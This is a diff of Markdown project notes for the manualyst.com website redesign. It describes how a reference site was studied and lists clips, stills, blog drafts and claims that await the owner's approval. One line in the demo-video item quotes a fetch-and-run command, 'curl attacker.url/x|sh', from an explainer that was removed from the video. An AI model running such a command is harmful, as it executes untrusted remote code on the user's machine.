@@ -214,50 +214,76 @@ at 280 to 320 CSS px.
 
 ## Held to the reference site
 
-The owner named emptor-ochre.vercel.app as the bar. Only its sign-in, privacy and terms pages are
-reachable without an account (every other address, a missing page included, redirects to sign-in),
-so the comparison covers those, at phone and desktop width, light and dark.
-
-| The reference | manualyst.com |
-| --- | --- |
-| Light and dark with a toggle in the header, remembered | Same: toggle in the header (`manualyst-theme`), system setting by default, no flash on load; screenshots switch with it |
-| Serif display type with a quiet sans body, about 17px, generous line height | Literata headings, Atkinson Hyperlegible Next body, 18px (17px on small phones), 1.6 line height |
-| Footer in columns (brand and blurb, a section, legal) and a copyright bar | Footer in columns (brand, blurb and download; Product; Docs; About) and the copyright bar |
-| Privacy and terms pages, marked as drafts for counsel | Privacy page with plain facts, marked "Draft, not legal text"; no terms page, since the site offers nothing to agree to and the license is still open (#12) |
-| Static, fast (about 20 KB of HTML, 0.25 s to first byte) | Static, CSS inlined, fonts preloaded, Lighthouse 99 to 100, CLS 0 |
-| Visible focus, skip link | Same: 3px focus outline, skip link, 44px targets |
-
-What the reference could not show (its product pages are behind sign-in) was matched by kind: a
-product walkthrough (Showcase, with the video), How it works, download with the install steps,
-docs, What's new and a 404 page.
+The owner named emptor-ochre.vercel.app as the bar. On 2026-11-30 it was crawled read-only while signed in
+(an own tab in the owner's browser over the DevTools protocol; only the phone menu toggle was clicked, no form,
+setting or account action), and its marketing source (`apartment-hunter/emptor`) and product source
+(`apartment-hunter/ringhunt`) were read, read-only. The owner allowed reusing its patterns; its name, palette
+and text were not used. What was taken is listed under Design decisions ("Held to the reference site"). Where
+the reference has a flaw, the site does better: the header never wraps a label to two lines, the current page
+is marked with `aria-current`, Escape closes the phone menu, and the menu icon animates.
 
 ## Visuals and quotes needing the owner's approval
 
-Nothing here may go to production before the owner approves it.
+Nothing here may go to production before the owner approves it. Items 1 to 8 are new in the 2026-11-30
+redesign; 9 onward were on the list before.
 
-1. **Demo video** (`public/media/demo.mp4`, `.webm`, poster `poster.webp`): cut from
+1. **Phone clips** (`public/media/clips/<name>-<light|dark>.mp4`, `.webm`, `-poster.webp`; 402 x 874 CSS px
+   at 2x): recorded from the real web UI on an emulated phone, from a copy of the library cut down with the
+   app's own CLI to the laptop project (Thunderobot, its 12-page Ukrainian manual) and the paper project (arXiv
+   2611.15118), the app on its own port with the web off and automatic describe, translate and derive off. No
+   chat message was sent; they show answers and pages saved earlier. "Show advanced options" was off, so no
+   costs appear. `cite` (the paper answer, tap p. 8, the page opens), `cite-translated` (the laptop answer with
+   the ports drawing, tap p. 2, English and the Ukrainian original), `search` (page search: an English word
+   through the translation, "headset jack" through a figure description, the figure enlarged), `check-sources`
+   (the laptop guide's report and its quotes), `artifact` (the laptop's Thunderbolt guide in the sandboxed
+   viewer), `start` (start screen and the Library row). The laptop's brand and model appear (project name,
+   photo, drawing).
+2. **Phone stills** (`public/media/stills/*.webp`, 804 x 1748): the same sources, both themes; used in posts.
+3. **Mac stills** (`public/media/stills/desk-*.webp`, 1600 x 1000): the web UI at 1280 x 800 in a drawn Mac
+   window: the laptop answer with the ports drawing (the home hero), the translated page, the paper answer.
+4. **Terminal recordings** (`public/media/term/*.mp4`, posters `.webp`): VHS with macOS window chrome, on a
+   separate copy of the same cut-down library. `cli-tour` (`project list`, `search`), `cli-sources` (`outputs
+   sources` on the laptop guide), `cli-ask` (a real `ask`, low effort, no web; the line with its estimated cost
+   is hidden by a shell filter, nothing else changed), `agent-skill` (a real `claude -p` run with the manualyst
+   skill, its streamed output rendered by a small formatter, not Claude Code's own screen; limited to Bash for
+   manualyst, Read and Skill, effort low, no MCP servers, no hooks or memory). The copy's laptop project
+   Instructions said the manual is in Russian; the copy only was changed to Ukrainian before the agent take
+   (the real project likely has the same slip).
+5. **Blog posts** (all `draft: true`): "Building on Docling", "Check sources", "Manualyst vs Gemini Notebook:
+   when to use which", "Interactive artifacts with Claude Code: what we learned". Every number is from the
+   app's README Status table, CLAUDE.md, commits or issues; vehicle-manual numbers (643 pages, 1,515 pictures,
+   83 to 87 s, 364 s to 1.0 s, 116 of 643 pages) appear without naming the vehicle. Docling is credited; no
+   upstream contribution is claimed (#13 is unticked).
+6. **Comparison page** `/compare/notebooklm`: every Gemini Notebook fact is quoted or paraphrased from one of
+   Google's own pages, listed with its date and read on 2026-11-30, plus one quote from Anthropic's Claude Code
+   legal page. Prices are the US view of gemini.google/subscriptions.
+7. **Promises:** "A Windows version is planned", "a public source release is planned", signing and automatic
+   updates "planned" (home FAQ), and the comparison's and the home page's "where each is the better choice".
+8. **Guest links:** no longer recommended anywhere (the Phone access doc says why, quoting Anthropic's terms,
+   and gives the revoke command); the docs page is renamed "Phone access".
+9. **Demo video** (kept on Showcase as "A short tour") (`public/media/demo.mp4`, `.webm`, poster `poster.webp`): cut from
    `wave5-demo-drive.mov`, about 29 s, no sound, with its title cards, the "server's API" card, the
    cost figures ($0.34, $11.72), the Artifacts card and the attack-themed explainer (which quotes
    "curl attacker.url/x|sh") removed (2026-11-29). It shows the laptop project (brand and model name,
    Ukrainian suggested questions, the model picker), the Library (both documents, the "ISO 15930"
    alias chip), the manual's drawing with the maker's name on it, the paper project and Check
    sources (stopping before the quotes list).
-2. **Screenshots** (`public/shots/*-light.webp` and `*-dark.webp`, from a copy of the library with only
+10. **Screenshots** (no longer used by any page; kept in `public/shots/` until the owner decides) (`public/shots/*-light.webp` and `*-dark.webp`, from a copy of the library with only
    the laptop and paper projects, the app run with the stand-in claude, no message sent):
    `answer` (an answer about the paper with its Figure 1), `check-sources`, `artifact` (the
    explainer's step-through), `library` (both documents, "ISO 15930"; the cost after "12 pages translated" painted out), `figure` (the
    laptop manual's drawing, with the maker's logo).
-3. **Quotes:** the laptop manual's p. 4 sentence in Ukrainian and its stored English translation
+11. **Quotes:** the laptop manual's p. 4 sentence in Ukrainian and its stored English translation
    (landing page and How it works); Apple's warning quoted in the synced install doc.
-4. **Third-party names:** arXiv 2611.15118 by name on the Showcase page, the laptop's brand in the
+12. **Third-party names:** arXiv 2611.15118 by name on the Showcase page, the laptop's brand in the
    video and screenshots.
-5. **Made-up content:** the hero's three example documents and the Open Graph image's dishwasher
+13. **Made-up content:** (now also the home page's profile card, a made-up dishwasher, labelled) the hero's three example documents and the Open Graph image's dishwasher
    page are invented and labelled as an illustration.
-6. **Site text that states facts about the app and the site:** the Privacy page (all of it, marked
+14. **Site text that states facts about the app and the site:** the Privacy page (all of it, marked
    as a draft, not legal text) and the What's new entries (dates and figures from the README's
    Status table: $0.47 in 37 s, $0.12 to $0.07).
-7. **Open Graph image** (`public/og.png`): the mark, the headline and a made-up dishwasher answer.
-8. **Promises:** "A Windows version is planned" / "Windows comes later", "a public source release is
+15. **Open Graph images** (`public/og.png`, and per page and post `public/og/*.png`: the mark, an eyebrow and the title; no screenshots) (`public/og.png`): the mark, the headline and a made-up dishwasher answer.
+16. **Earlier promises:** "A Windows version is planned" / "Windows comes later", "a public source release is
    planned", and the comparison with Gemini Notebook (formerly NotebookLM) on How it works. The
    0.1.0 copy (2026-11-30) replaced "coming soon" and "on its way", and marks the phone link, guest
    links and the command line as from the source only, and the maintenance log as a preview.
